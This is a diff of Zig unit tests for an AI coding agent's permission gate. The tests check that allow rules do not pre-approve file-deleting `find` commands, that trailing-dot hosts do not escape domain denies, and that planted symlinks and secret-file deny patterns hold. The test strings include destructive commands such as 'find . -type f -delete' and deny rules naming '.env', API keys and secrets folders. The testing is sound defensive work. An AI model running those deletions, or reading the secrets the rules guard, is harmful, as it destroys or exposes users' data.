@@ -2608,7 +4176,50 @@ test "permissions-settings-002: an allow rule fails closed on a separator or a r
     try find_store.addRule(.allow, .global, "Bash", "find", "settings.json", 0, "project");
     try testing.expectEqual(
         Action.allow,
-        find_store.decide("/repo", "Bash", "command=find . -name '*.zig' -exec wc -l {} \\;").?.action,
+        find_store.decide("/repo", "Bash", "command=find . -name 'a;b'").?.action,
+    );
+    // bench-r15: but a `find` ACTION is where a prefix rule stops short.
+    // Documented (permissions, "Exec wrappers and `find` actions"): "A prefix
+    // rule like `Bash(watch *)` or `Bash(find *)` can't auto-approve the
+    // following commands, so in Manual mode they prompt ... `find`: with an
+    // action that runs commands, deletes files, or writes files, such as
+    // `-exec`, `-delete`, `-rm`, or `-fprint`, or with `-files0-from`."
+    //
+    // This case used to be asserted as an ALLOW, which is the hole bench
+    // scenario `find-prefix-rule-does-not-approve-a-find-with-a-delete-action`
+    // names: `Bash(find:*)` handed a file-deleting command a pre-approval
+    // nobody granted. It was masked for a while by the Bash tool refusing
+    // every `find` outright, which that refusal no longer does on a platform
+    // whose default tool set has no `Glob`.
+    for ([_][]const u8{
+        "command=find . -name '*.zig' -exec wc -l {} \\;",
+        "command=find . -type f -delete",
+        "command=find . -name '*.log' -execdir rm {} +",
+        "command=find . -fprint out.txt",
+        "command=find . -files0-from list.txt",
+        // An unquoted glob could itself expand to one of those actions.
+        "command=find . -name *.zig",
+        // So could a word the text does not fully determine. A backslash
+        // escape is one: `find . -dele\te` is `-delete`, which is why
+        // `bash_read_only.literalWord` refuses an escaped word outright.
+        "command=find . -name a\\;b",
+        // And the carve-out is asked of the same stripped view the allow
+        // match uses, so a documented wrapper does not walk past it.
+        "command=timeout 30 find . -type f -delete",
+    }) |args| {
+        testing.expect(find_store.decide("/repo", "Bash", args) == null) catch |err| {
+            std.debug.print("expected no allow for: {s}\n", .{args});
+            return err;
+        };
+    }
+
+    // An EXACT rule names the action itself, so it still covers it.
+    var exact_store = Store.init(testing.allocator);
+    defer exact_store.deinit();
+    try exact_store.addRule(.allow, .global, "Bash", "find . -type f -delete", "settings.json", 0, "project");
+    try testing.expectEqual(
+        Action.allow,
+        exact_store.decide("/repo", "Bash", "command=find . -type f -delete").?.action,
     );
 }
 
@@ -2636,8 +4247,18 @@ test "permissions-settings-007: the gate reads the path the dispatcher will open
     var store = Store.init(testing.allocator);
     defer store.deinit();
 
-    try store.addRule(.allow, .global, "Read", "/repo/**", "settings.json", 0, "project");
-    try store.addRule(.allow, .global, "Write", "/repo/**", "settings.json", 0, "project");
+    // `//repo/**`, not `/repo/**`: the subject here is WHICH path argument
+    // the gate judges, and a single leading slash is the settings-source
+    // anchor rather than the filesystem root ("A pattern like
+    // `/Users/alice/file` isn't an absolute path ... Use `//Users/alice/file`
+    // for absolute paths" -- `PatternAnchor`), so the one-slash spelling
+    // would resolve to `/repo/repo/**` here and say nothing about the
+    // argument order.
+    try store.addRule(.allow, .global, "Read", "//repo/**", "settings.json", 0, "project");
+    // `Edit`, not `Write`: a path-scoped `Write(...)` rule matches nothing at
+    // all ("use `Edit(docs/**)` in place of `Write(docs/**)`"), and `Edit` is
+    // the spelling that reaches a Write call. See the bench-r20 test below.
+    try store.addRule(.allow, .global, "Edit", "//repo/**", "settings.json", 0, "project");
 
     // The dispatcher resolves `path` first, so `path` is what the gate judges.
     try testing.expectEqual(Action.allow, store.decide("/repo", "Read", "path=/repo/README.md").?.action);
@@ -2701,7 +4322,12 @@ test "permissions-settings-007: a Read deny rule survives .., a relative path an
     // A symlink the agent could have planted inside the workspace.
     try tmp.dir.symLink(rt.io, "../secrets", "proj/escape", .{});
 
-    const pattern = try std.fmt.allocPrint(testing.allocator, "{s}/secrets/**", .{root});
+    // The extra leading slash makes this `//<abs path>`, the documented
+    // FILESYSTEM-ROOT anchor. A SINGLE leading slash would anchor at the
+    // rule's settings source instead -- see `PatternAnchor` -- and this test
+    // is about path RESOLUTION (`..`, a relative spelling, a planted
+    // symlink), not about anchoring.
+    const pattern = try std.fmt.allocPrint(testing.allocator, "/{s}/secrets/**", .{root});
     defer testing.allocator.free(pattern);
 
     var store = Store.init(testing.allocator);
@@ -2743,7 +4369,8 @@ test "permissions-settings-007: an allow path rule is judged on the resolved pat
     try tmp.dir.writeFile(rt.io, .{ .sub_path = "private/secret.txt", .data = "x" });
     try tmp.dir.symLink(rt.io, "../private/secret.txt", "work/leak.txt", .{});
 
-    const pattern = try std.fmt.allocPrint(testing.allocator, "{s}/work/**", .{root});
+    // `//<abs path>`, the filesystem-root anchor: see the sibling test above.
+    const pattern = try std.fmt.allocPrint(testing.allocator, "/{s}/work/**", .{root});
     defer testing.allocator.free(pattern);
 
     var store = Store.init(testing.allocator);
@@ -2819,6 +4446,70 @@ test "permissions-settings-008: a tool-wide domain deny covers every host" {
     try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "url=https://anything.example/x").?.action);
     // A call with no readable url fails closed for a deny rule.
     try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "{}").?.action);
+}
+
+test "permissions-r18: a trailing dot on the host does not walk past a domain deny" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+
+    // The shape of the bypass: an explicit project deny under a user-scope
+    // `allow WebFetch(domain:*)`, so a host that fails to match the deny is
+    // actively permitted rather than merely unresolved.
+    try store.addRule(.deny, .global, "WebFetch", "domain:example.com", "settings.json", 0, "project");
+    try store.addRule(.allow, .global, "WebFetch", "domain:*", "settings.json", 0, "user");
+
+    // The fully-qualified spelling of the same name.
+    try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "url=https://example.com./index.html").?.action);
+    // ...and the plain one still, with and without a sub-domain.
+    try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "url=https://example.com/index.html").?.action);
+    try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "url=https://api.example.com./x").?.action);
+    // A second dot is not a hostname: only one label separator comes off, so
+    // `example.com..` must not be normalised into a match either way.
+    try testing.expectEqual(Action.allow, store.decide("/repo", "WebFetch", "url=https://example.com../x").?.action);
+    // The look-alike is still not the name.
+    try testing.expectEqual(Action.allow, store.decide("/repo", "WebFetch", "url=https://not-example.com./x").?.action);
+}
+
+test "permissions-r18: a trailing dot is stripped from the rule as well as the host" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+
+    // Rule fully qualified, host plain -- the equivalence runs both ways.
+    try store.addRule(.deny, .global, "WebFetch", "domain:evil.com.", "settings.json", 0, "project");
+    // The `*.` and glob arms get the same normalisation.
+    try store.addRule(.deny, .global, "WebFetch", "domain:*.wild.test.", "settings.json", 0, "project");
+    try store.addRule(.deny, .global, "WebFetch", "domain:globbed.*", "settings.json", 0, "project");
+
+    try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "url=https://evil.com/x").?.action);
+    try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "url=https://evil.com./x").?.action);
+    try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "url=https://a.wild.test./x").?.action);
+    try testing.expectEqual(Action.deny, store.decide("/repo", "WebFetch", "url=https://globbed.org./x").?.action);
+    try testing.expect(store.decide("/repo", "WebFetch", "url=https://other.test./x") == null);
+}
+
+test "permissions-r18: normalisation never widens a rule into the bare any-host wildcard" {
+    // `*.` is not a hostname with a root label; stripping it to `*` would
+    // turn a rule that matched nothing into one that allows every fetch.
+    try testing.expectEqualStrings("*.", stripTrailingDot("*."));
+    try testing.expectEqualStrings(".", stripTrailingDot("."));
+    try testing.expectEqualStrings("", stripTrailingDot(""));
+    try testing.expectEqualStrings("example.com", stripTrailingDot("example.com."));
+    try testing.expectEqualStrings("example.com", stripTrailingDot("example.com"));
+    try testing.expectEqualStrings("example.com.", stripTrailingDot("example.com.."));
+    try testing.expectEqualStrings("*.example.com", stripTrailingDot("*.example.com."));
+
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    try store.addRule(.allow, .global, "WebFetch", "domain:*.", "settings.json", 0, "project");
+    try testing.expect(store.decide("/repo", "WebFetch", "url=https://anything.example/x") == null);
+
+    // A URL whose host cannot be read still fails closed for deny/ask and
+    // open for nothing: the normalisation sits after that check.
+    var closed = Store.init(testing.allocator);
+    defer closed.deinit();
+    try closed.addRule(.deny, .global, "WebFetch", "domain:example.com.", "settings.json", 0, "project");
+    try testing.expectEqual(Action.deny, closed.decide("/repo", "WebFetch", "{}").?.action);
+    try testing.expectEqual(Action.deny, closed.decide("/repo", "WebFetch", "url=").?.action);
 }
 
 test "permissions-settings-006: disableBypassPermissionsMode is read from the policy scope" {
@@ -3010,6 +4701,60 @@ test "decide: deny respects workspace scope" {
     try testing.expectEqual(Action.deny, store.decide("/repo/src", "Bash", "{}").?.action);
     // Outside the workspace, the scoped deny does not apply -> global allow.
     try testing.expectEqual(Action.allow, store.decide("/other", "Bash", "{}").?.action);
+}
+
+test "bench-r16: the documented allow/deny asymmetry for a server name containing __" {
+    // permissions, MCP: "For a server named `reports__v2`, write
+    // `mcp__reports__v2__*`. The bare `mcp__reports__v2` and the shorter
+    // `mcp__reports` don't match its tools as allow rules, because Claude Code
+    // reads both as rules for a server named `reports`. As a deny or ask rule,
+    // though, each of those two names also covers every tool of the
+    // `reports__v2` server."
+    const tool = "mcp__reports__v2__write_probe";
+    const from_v2: CallContext = .{ .mcp_server = "reports__v2" };
+
+    // The documented wildcard form, with the WHOLE server name, is the allow
+    // rule that reaches the server's tools.
+    try testing.expect(toolMatchesCall(.allow, "mcp__reports__v2__*", tool, from_v2));
+    // Neither shorter spelling is an allow rule for it.
+    try testing.expect(!toolMatchesCall(.allow, "mcp__reports", tool, from_v2));
+    try testing.expect(!toolMatchesCall(.allow, "mcp__reports__v2", tool, from_v2));
+    // Both of them are deny and ask rules for it, and remain so -- with or
+    // without a resolved server, since the deny direction never needs one.
+    for ([_]Action{ .deny, .ask }) |action| {
+        try testing.expect(toolMatchesCall(action, "mcp__reports", tool, from_v2));
+        try testing.expect(toolMatchesCall(action, "mcp__reports__v2", tool, from_v2));
+        try testing.expect(toolMatches(action, "mcp__reports", tool));
+        try testing.expect(toolMatches(action, "mcp__reports__v2", tool));
+        // The namespace boundary is the `__` the canonical scheme writes: a
+        // deny rule may be wide, but not wide by accident.
+        try testing.expect(!toolMatches(action, "mcp__report", tool));
+        try testing.expect(!toolMatches(action, "mcp__reports__v", tool));
+        try testing.expect(!toolMatches(action, "mcp__reports__v2__write", tool));
+        try testing.expect(!toolMatches(action, "mcp__reports__v2__write_probe_x", tool));
+    }
+
+    // The server-level allow form still means "any tool provided by that
+    // server" when the rule names the server that really provides it.
+    try testing.expect(toolMatchesCall(.allow, "mcp__reports__v2", "mcp__reports__v2", from_v2));
+    try testing.expect(toolMatchesCall(
+        .allow,
+        "mcp__puppeteer",
+        "mcp__puppeteer__navigate",
+        .{ .mcp_server = "puppeteer" },
+    ));
+    // And a server configured as `my.server` answers to the underscored
+    // spelling the canonical scheme gave it, not to the dotted one.
+    try testing.expect(toolMatchesCall(
+        .allow,
+        "mcp__my_server",
+        "mcp__my_server__write_probe",
+        .{ .mcp_server = "my_server" },
+    ));
+
+    // With no resolved server -- a surface that has no MCP client in hand --
+    // the gate reads the name exactly as it always has.
+    try testing.expect(toolMatches(.allow, "mcp__reports", tool));
 }
 
 test "args pattern with star uses glob, plain stays substring" {
@@ -4293,6 +6038,59 @@ test "an ephemeral rule matches like any other but is never serialized" {
     try testing.expect(reloaded.decideRawCommand(root, "Bash", "curl https://example.com") == null);
 }
 
+test "a session rule matches, is never serialized, and outlives the turn" {
+    // A PermissionRequest hook's `addRules` entry with `destination:
+    // "session"` -- "in-memory only, discarded when the session ends". Two
+    // properties, and the second is the whole point of the entry:
+    //   * it never reaches rules.tsv (like a per-turn `allowed-tools` grant);
+    //   * an unrelated slash command's turn ending does NOT revoke it, so it
+    //     really does pre-approve a FOLLOWING call.
+    const allocator = testing.allocator;
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const root = try @import("test_helpers.zig").tmpDirCwd(allocator, &tmp);
+    defer allocator.free(root);
+    const rules_path = try std.fs.path.join(allocator, &.{ root, "permissions", "rules.tsv" });
+    defer allocator.free(rules_path);
+
+    var store = Store.init(allocator);
+    defer store.deinit();
+
+    try store.addSessionRuleString(.allow, .{ .workspace = root }, "Bash", "", "PermissionRequest hook");
+
+    // It is a rule: the matcher honours it.
+    const decided = store.decideRawCommand(root, "Bash", "touch second.txt").?;
+    try testing.expectEqual(Action.allow, decided.action);
+
+    // A turn-scoped grant made after it, then revoked, leaves it standing.
+    const mark = store.ephemeralCount();
+    try testing.expectEqual(@as(usize, 0), mark);
+    try store.addEphemeralRuleString(.allow, .global, "WebSearch", "", "command allowed-tools");
+    store.truncateEphemeral(mark);
+    try testing.expect(store.decide(root, "WebSearch", "") == null);
+    try testing.expect(store.decideRawCommand(root, "Bash", "touch second.txt") != null);
+
+    // Even the hardest revoke (`/rewind`'s truncateEphemeral(0)) does not
+    // touch it, and it is never written to disk.
+    store.truncateEphemeral(0);
+    try testing.expect(store.decideRawCommand(root, "Bash", "touch second.txt") != null);
+    try store.saveToFile(rules_path);
+    var reloaded = Store.init(allocator);
+    defer reloaded.deinit();
+    _ = try reloaded.loadFromFile(rules_path);
+    try testing.expectEqual(@as(usize, 0), reloaded.rules.items.len);
+}
+
+test "a session rule does not carry the outside-the-working-directories grant" {
+    // Only a settings `permissions.allow` entry does (`RuleOrigin`). A hook
+    // that wants to move the filesystem boundary has `addDirectories`.
+    const allocator = testing.allocator;
+    var store = Store.init(allocator);
+    defer store.deinit();
+    try store.addSessionRuleString(.allow, .global, "Write", "", "PermissionRequest hook");
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Write"));
+}
+
 test "truncateEphemeral revokes only the ephemeral rules added since the mark" {
     const allocator = testing.allocator;
     var store = Store.init(allocator);
@@ -4416,6 +6214,223 @@ test "bench-r1: a BARE tool-name rule still means exactly that tool" {
     try testing.expectEqual(Action.allow, edit.?.action);
     try testing.expect(store.decide("/ws", "Write", args) == null);
     try testing.expect(store.decide("/ws", "NotebookEdit", args) == null);
+}
+
+test "bench-r20: a path-scoped Write/Glob/Grep rule covers nothing" {
+    // "It accepts a rule with a path other than `*` for one of the tools
+    // below but doesn't match a read, search, or edit against it. A
+    // `Grep(docs/**)` deny rule doesn't stop Grep from searching `docs`."
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Write(./notes/**)", "", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "MultiEdit(./notes/**)", "", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "NotebookEdit(./notes/**)", "", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "Grep(./docs/**)", "", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "Glob(./docs/**)", "", "project");
+
+    const write_args = try pathArgsJson(alloc, "/ws/notes/out.txt");
+    defer alloc.free(write_args);
+    for ([_][]const u8{ "Write", "MultiEdit", "NotebookEdit", "Edit" }) |tool| {
+        testing.expect(store.decide("/ws", tool, write_args) == null) catch |err| {
+            std.debug.print("expected no match for {s}\n", .{tool});
+            return err;
+        };
+    }
+    for ([_][]const u8{ "Grep", "Glob", "Read" }) |tool| {
+        testing.expect(store.decide("/ws", tool, "path=/ws/docs") == null) catch |err| {
+            std.debug.print("expected no match for {s}\n", .{tool});
+            return err;
+        };
+    }
+    // Nor through the file-access entry point a Bash operand uses.
+    try testing.expect(store.decideFileAccess("/ws", .write, "/ws/notes/out.txt") == null);
+    try testing.expect(store.decideFileAccess("/ws", .read, "/ws/docs/hit.txt") == null);
+    try testing.expect(!store.anyFileRuleCouldMatch("/ws", .read));
+    try testing.expect(!store.anyFileRuleCouldMatch("/ws", .write));
+
+    // The spellings the docs tell the operator to write instead still cover
+    // the same calls, so the advice is actionable and not just a warning.
+    var edit = Store.init(alloc);
+    defer edit.deinit();
+    try edit.addSettingsFileRuleString(.deny, .global, "Edit(./notes/**)", "", "project");
+    try edit.addSettingsFileRuleString(.deny, .global, "Read(./docs/**)", "", "project");
+    try testing.expectEqual(Action.deny, edit.decide("/ws", "Write", write_args).?.action);
+    try testing.expectEqual(Action.deny, edit.decide("/ws", "Grep", "path=/ws/docs").?.action);
+}
+
+test "bench-r20: the inert spelling is only the path-scoped one" {
+    // "To match every use of one of these tools regardless of path, write
+    // only the tool name", and the exemption is "a rule with a path other
+    // than `*`". The parameter form is a different documented rule shape
+    // about an input field, not a path.
+    const alloc = testing.allocator;
+    const args = try pathArgsJson(alloc, "/ws/notes/out.txt");
+    defer alloc.free(args);
+
+    {
+        var bare = Store.init(alloc);
+        defer bare.deinit();
+        try bare.addSettingsFileRuleString(.allow, .global, "Write", "", "user");
+        try testing.expectEqual(Action.allow, bare.decide("/ws", "Write", args).?.action);
+    }
+    {
+        var star = Store.init(alloc);
+        defer star.deinit();
+        try star.addSettingsFileRuleString(.deny, .global, "Grep(*)", "", "user");
+        try testing.expectEqual(Action.deny, star.decide("/ws", "Grep", "path=/ws/docs").?.action);
+    }
+    {
+        var param = Store.init(alloc);
+        defer param.deinit();
+        try param.addSettingsFileRuleString(.deny, .global, "Grep(multiline:true)", "", "user");
+        try testing.expectEqual(
+            Action.deny,
+            param.decide("/ws", "Grep", "{\"pattern\":\"x\",\"multiline\":true}").?.action,
+        );
+    }
+    {
+        // And a path-scoped Write allow rule grants nothing either -- the
+        // same change, in the direction that only ever tightens.
+        var allow = Store.init(alloc);
+        defer allow.deinit();
+        try allow.addSettingsFileRuleString(.allow, .global, "Write(./notes/**)", "", "user");
+        try testing.expect(allow.decide("/ws", "Write", args) == null);
+    }
+}
+
+test "bench-r20-r2: a separator-free file-tool pattern is content, not a path" {
+    // The exemption is about "a rule with a path other than `*`". A
+    // separator-free pattern on a file tool is not a path rule at all: it is
+    // globbed unanchored against the call's OTHER arguments -- the
+    // replacement text, the search pattern, the `content` field -- which is
+    // exactly what `pathContentMatches`'s deny/ask tail and
+    // `filePathIfPatternCovers`'s `null` already say in this file. Voiding
+    // these is fail-OPEN for a deny rule, so they keep matching.
+    const alloc = testing.allocator;
+
+    {
+        var store = Store.init(alloc);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.deny, .global, "Write(*API_KEY*)", "", "project");
+        try testing.expectEqual(
+            Action.deny,
+            store.decide(
+                "/ws",
+                "Write",
+                "{\"file_path\":\"/ws/app.env\",\"content\":\"API_KEY=sk-live-1\"}",
+            ).?.action,
+        );
+    }
+    {
+        var store = Store.init(alloc);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.deny, .global, "MultiEdit(*secret*)", "", "project");
+        try testing.expectEqual(
+            Action.deny,
+            store.decide(
+                "/ws",
+                "MultiEdit",
+                "{\"file_path\":\"/ws/a.txt\",\"new_string\":\"the secret value\"}",
+            ).?.action,
+        );
+    }
+    {
+        var store = Store.init(alloc);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.deny, .global, "Grep(TODO*)", "", "project");
+        try testing.expectEqual(
+            Action.deny,
+            store.decide("/ws", "Grep", "{\"pattern\":\"TODO fix\",\"path\":\"/ws/src\"}").?.action,
+        );
+    }
+    {
+        var store = Store.init(alloc);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.deny, .global, "Glob(*.pem*)", "", "project");
+        try testing.expectEqual(
+            Action.deny,
+            store.decide("/ws", "Glob", "{\"pattern\":\"**/*.pem\"}").?.action,
+        );
+    }
+
+    // The same four shapes at the predicate itself, so the "not inert"
+    // answer is pinned even where the unanchored glob happens not to fire
+    // (`Glob(*.pem)` has to match the WHOLE serialized blob, which ends
+    // `"}`): whether the rule is dropped and whether it then matches are two
+    // separate questions, and only the first one is this lane's change.
+    for ([_][]const u8{
+        "Write(*API_KEY*)",
+        "MultiEdit(*secret*)",
+        "Grep(TODO*)",
+        "Glob(*.pem)",
+        // A deny of everything stays a deny of everything.
+        "Write(**)",
+    }) |spelling| {
+        var store = Store.init(alloc);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.deny, .global, spelling, "", "project");
+        testing.expect(store.rules.items.len == 1 and !pathScopedRuleIsInert(&store.rules.items[0])) catch |err| {
+            std.debug.print("expected NOT inert: {s}\n", .{spelling});
+            return err;
+        };
+    }
+
+    // And the inert check still answers "inert" for every spelling that
+    // really does read as a path.
+    for ([_][]const u8{
+        "Write(docs/**)",
+        "Write(./notes/**)",
+        "Grep(./docs/**)",
+        "Grep(/etc/**)",
+        "Glob(~/secrets/**)",
+        "Grep(**/src/**)",
+        "NotebookEdit(nb/x.ipynb)",
+    }) |spelling| {
+        var store = Store.init(alloc);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.deny, .global, spelling, "", "project");
+        testing.expect(store.rules.items.len == 1 and pathScopedRuleIsInert(&store.rules.items[0])) catch |err| {
+            std.debug.print("expected inert: {s}\n", .{spelling});
+            return err;
+        };
+    }
+}
+
+test "bench-r20-r2: an inert path rule says so, naming the spelling to use" {
+    // The carve-out is the one place this gate lets a DENY through, and the
+    // rule is still stored so `/permissions` can show it. Without a line at
+    // load time the only evidence an operator gets that `Write(secret/**)`
+    // closed nothing is the file that was written.
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Write(secret/**)", "", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "Grep(secrets/**)", "", "project");
+    try testing.expectEqual(@as(usize, 2), store.rules.items.len);
+
+    var out = std_io.StringBuilder.init(alloc);
+    defer out.deinit();
+    try writeInertPathRuleWarning(out.writer(), &store.rules.items[0]);
+    try testing.expectEqualStrings(
+        "zcode: warning: deny rule 'Write(secret/**)' (project) names a path for a tool " ++
+            "whose path rules are not matched; write 'Edit(secret/**)' instead. " ++
+            "This rule matches nothing.\n",
+        out.items(),
+    );
+
+    // The replacement is per FAMILY, the way the docs give it: `Edit` for the
+    // file-mutation tools, `Read` for the search tools.
+    var search = std_io.StringBuilder.init(alloc);
+    defer search.deinit();
+    try writeInertPathRuleWarning(search.writer(), &store.rules.items[1]);
+    try testing.expect(std.mem.indexOf(u8, search.items(), "write 'Read(secrets/**)' instead") != null);
+
+    try testing.expectEqualStrings("Edit", inertPathRuleReplacement("Write"));
+    try testing.expectEqualStrings("Edit", inertPathRuleReplacement("MultiEdit"));
+    try testing.expectEqualStrings("Edit", inertPathRuleReplacement("NotebookEdit"));
+    try testing.expectEqualStrings("Read", inertPathRuleReplacement("Grep"));
+    try testing.expectEqualStrings("Read", inertPathRuleReplacement("Glob"));
 }
 
 test "bench-r1: readDeniesPath covers the context assembler's auto-injection" {
@@ -4662,4 +6677,982 @@ test "bench-r2: disableBypassPermissionsMode is honoured from the ordinary setti
         .data = "{\"permissions\":{\"disableBypassPermissionsMode\":\"disable\"}}",
     });
     try testing.expect(bypassPermissionsDisabledInSettings(alloc, cwd, null));
+}
+
+test "widensToolOutsideWorkspace tells a settings bare tool name apart from Tool(*)" {
+    const allocator = testing.allocator;
+
+    {
+        var store = Store.init(allocator);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.allow, .global, "Write", "", "user");
+        // Both spellings mean "every call" to the matcher...
+        try testing.expectEqual(Action.allow, store.decide("/repo", "Write", "file_path=/x").?.action);
+        // ...but only the bare one carries the outside-the-workspace grant.
+        try testing.expect(store.widensToolOutsideWorkspace("/repo", "Write"));
+    }
+
+    {
+        var store = Store.init(allocator);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.allow, .global, "Write(*)", "", "user");
+        try testing.expectEqual(Action.allow, store.decide("/repo", "Write", "file_path=/x").?.action);
+        try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Write"));
+    }
+
+    {
+        var store = Store.init(allocator);
+        defer store.deinit();
+        try store.addSettingsFileRuleString(.allow, .global, "Write(docs/**)", "", "user");
+        try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Write"));
+    }
+}
+
+test "widensToolOutsideWorkspace is per tool, and a blanket or non-allow rule does not grant it" {
+    const allocator = testing.allocator;
+    var store = Store.init(allocator);
+    defer store.deinit();
+
+    // "write the bare name of each tool you want" -- no family substitution.
+    try store.addSettingsFileRuleString(.allow, .global, "Edit", "", "user");
+    try testing.expect(store.widensToolOutsideWorkspace("/repo", "Edit"));
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Write"));
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "NotebookEdit"));
+
+    // A blanket tool glob is not the bare name of a tool. (It may be
+    // rejected outright as a dead allow rule, which is also fine here.)
+    store.addSettingsFileRuleString(.allow, .global, "*", "", "user") catch {};
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Write"));
+
+    // Only `allow` grants it.
+    try store.addSettingsFileRuleString(.deny, .global, "NotebookEdit", "", "user");
+    try store.addSettingsFileRuleString(.ask, .global, "MultiEdit", "", "user");
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "NotebookEdit"));
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "MultiEdit"));
+}
+
+test "widensToolOutsideWorkspace honours the rule's workspace scope" {
+    const allocator = testing.allocator;
+    var store = Store.init(allocator);
+    defer store.deinit();
+
+    try store.addSettingsFileRuleString(.allow, .{ .workspace = "/repo-a" }, "Write", "", "project");
+    try testing.expect(store.widensToolOutsideWorkspace("/repo-a", "Write"));
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo-b", "Write"));
+}
+
+test "a rule added as a tool/content pair is not read as the bare spelling" {
+    const allocator = testing.allocator;
+    var store = Store.init(allocator);
+    defer store.deinit();
+
+    // `rules.tsv` rows and `/permissions add <tool> <content>` carry no
+    // spelling to read, so they fail closed: no widening. (A `Write(*)` rule
+    // flushed to rules.tsv and reloaded must not come back as the wider
+    // bare form.)
+    try store.addRule(.allow, .global, "Write", "", "", 0, "user");
+    try testing.expectEqual(Action.allow, store.decide("/repo", "Write", "file_path=/x").?.action);
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Write"));
+}
+
+test "--allowedTools Write pre-approves the tool without widening it outside the workspace" {
+    const allocator = testing.allocator;
+    var store = Store.init(allocator);
+    defer store.deinit();
+
+    // The documented grant is a property of a settings `permissions.allow`
+    // entry ("write the bare name of each tool you want"). `--allowedTools`
+    // shares the rule-string grammar but is a different surface, and a
+    // headless `zcode -p --allowedTools Write,Edit` must not quietly lose
+    // workspace containment -- the one guard that invocation has left. So
+    // the flag pre-approves the call and nothing more.
+    try store.loadFromCliToolFlags("Write,Edit", "");
+    try testing.expectEqual(Action.allow, store.decide("/repo", "Write", "file_path=/x").?.action);
+    try testing.expectEqual(Action.allow, store.decide("/repo", "Edit", "file_path=/x").?.action);
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Write"));
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Edit"));
+}
+
+test "a slash command's allowed-tools frontmatter does not widen a file tool outside the workspace" {
+    const allocator = testing.allocator;
+    var store = Store.init(allocator);
+    defer store.deinit();
+
+    // Same reasoning: `allowed-tools: Write` in a command or skill header is
+    // a per-turn grant from a file the model's own context can name, not an
+    // operator's settings decision, so it stops at pre-approval.
+    try store.addEphemeralRuleString(.allow, .global, "Write", "", "command");
+    try testing.expectEqual(Action.allow, store.decide("/repo", "Write", "file_path=/x").?.action);
+    try testing.expect(!store.widensToolOutsideWorkspace("/repo", "Write"));
+}
+
+test "a settings permissions.allow bare entry is the one spelling that widens" {
+    const allocator = testing.allocator;
+    var store = Store.init(allocator);
+    defer store.deinit();
+
+    try store.addSettingsFileRuleString(.allow, .global, "Write", "settings.json", "user");
+    try testing.expect(store.widensToolOutsideWorkspace("/repo", "Write"));
+}
+
+test "bench-r9: a ! negation carves a named file out of a deny pattern above it" {
+    // Documented (permissions, "Special characters and `!` negation"): "In
+    // one settings file's `deny` list, `Read(*.env)` followed by
+    // `Read(!sample.env)` blocks every file whose name ends in `.env` at any
+    // depth, except files named `sample.env`."
+    //
+    // `!` was absent from the grammar entirely, so `Read(!sample.env)` was
+    // stored as an ordinary deny rule on the literal string `!sample.env` --
+    // which matches no path -- while the sibling `Read(*.env)` matched
+    // `sample.env` through the basename branch. Both files were refused and
+    // the carve-out was dropped with no diagnostic.
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Read(*.env)", "settings.json", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "Read(!sample.env)", "settings.json", "project");
+
+    const sample = try pathArgsJson(alloc, "/ws/sample.env");
+    defer alloc.free(sample);
+    const secret = try pathArgsJson(alloc, "/ws/secret.env");
+    defer alloc.free(secret);
+
+    try testing.expect(store.decide("/ws", "Read", sample) == null);
+    try testing.expectEqual(Action.deny, store.decide("/ws", "Read", secret).?.action);
+
+    // The same answer through the path-only seam the Bash gate asks.
+    try testing.expect(!store.readDeniesPath("/ws", "/ws/sample.env"));
+    try testing.expect(store.readDeniesPath("/ws", "/ws/secret.env"));
+
+    // The negation entry decides nothing on its own, so it must not be the
+    // rule `/permissions explain` reports as the match for the path it
+    // carves out, and it must not act as a deny on the literal name.
+    try testing.expect(store.match("/ws", "Read", sample) == null);
+}
+
+test "bench-r9: a ! negation listed first carves nothing out" {
+    // "A `!` rule listed first carves nothing out." The fail-closed
+    // direction: with the order reversed, `sample.env` stays blocked.
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Read(!sample.env)", "settings.json", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "Read(*.env)", "settings.json", "project");
+
+    try testing.expect(store.readDeniesPath("/ws", "/ws/sample.env"));
+}
+
